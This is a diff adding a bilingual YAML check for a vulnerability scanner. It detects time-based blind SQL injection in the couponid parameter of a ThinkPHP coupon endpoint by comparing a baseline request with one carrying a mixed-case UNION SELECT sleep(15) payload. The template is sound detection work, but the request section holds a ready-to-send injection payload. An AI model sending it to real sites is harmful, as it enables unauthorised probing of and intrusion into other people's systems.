@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv-tp-checkcode-time-sqli
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /index.php?s=/home/user/checkcode/
+    Headers: "Content-Type: multipart/form-data; boundary=TssPocB6k2"
+    PostData: "--TssPocB6k2\r\nContent-Disposition: form-data; name=\"couponid\"\r\n\r\n1\r\n--TssPocB6k2--\r\n"
+    AdditionalParams: ''
+    Remark: 基线包：正常 couponid=1，用于耗时比对
+    ExecuteCondition: ''
+  - Method: POST
+    Url: /index.php?s=/home/user/checkcode/
+    Headers: "Content-Type: multipart/form-data; boundary=TssPocB6k2"
+    PostData: "--TssPocB6k2\r\nContent-Disposition: form-data; name=\"couponid\"\r\n\r\n1')UniOn SelEct slEEp(15)#\r\n--TssPocB6k2--\r\n"
+    AdditionalParams: ''
+    Remark: 注入包：couponid 闭合后注入 sleep(15)，基于基线耗时判定
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    BaselineIndex: 0
+    Target: body
+    Condition: gt_baseline
+    Content: '10000'
+    DeltaMs: 10000
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '8.6'
+Fingerprint: ThinkPHP
+Lang:
+  - php
+Tags:
+  - sqli
+  - thinkphp
+  - time-based
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ThinkPHP checkcode couponid 时间盲注（基线耗时比对）
+    Description: |
+      ThinkPHP 常见优惠券业务模块 /home/user/checkcode 的 couponid 参数未过滤，
+      存在时间盲注（sleep）。
+      判定依据（**基线耗时比对**）：第 0 步发送正常 couponid=1 作基线，第 1 步注入
+      sleep(15)；仅当注入请求比基线慢 10 秒以上才判定（自适应网络，弱网不会误报）。
+      已知边界：时间盲注本身对目标有 15 秒延迟压力，任务结束时会按平台机制复验一次，
+      仍命中才保留，进一步压误报。
+    Solution: |
+      couponid 参数 intval 强转；SQL 参数化；升级 ThinkPHP 修复版本。
+  en:
+    Name: ThinkPHP checkcode couponid Time-based Blind SQL Injection (Baseline Compare)
+    Description: |
+      The couponid parameter of the common ThinkPHP coupon module /home/user/checkcode is
+      unfiltered and vulnerable to time-based (sleep) blind injection.
+      Detection (baseline timing): step 0 sends couponid=1 as baseline, step 1 injects
+      sleep(15); only when the injected request is 10+ seconds slower than baseline does it
+      count (network-adaptive; slow links will not false-positive).
+      Known limits: the sleep adds 15s load to the target; the platform re-verifies
+      time-based hits at task end and keeps only reproducible ones, further suppressing
+      false positives.
+    Solution: |
+      intval-cast couponid; parameterize SQL; upgrade ThinkPHP.
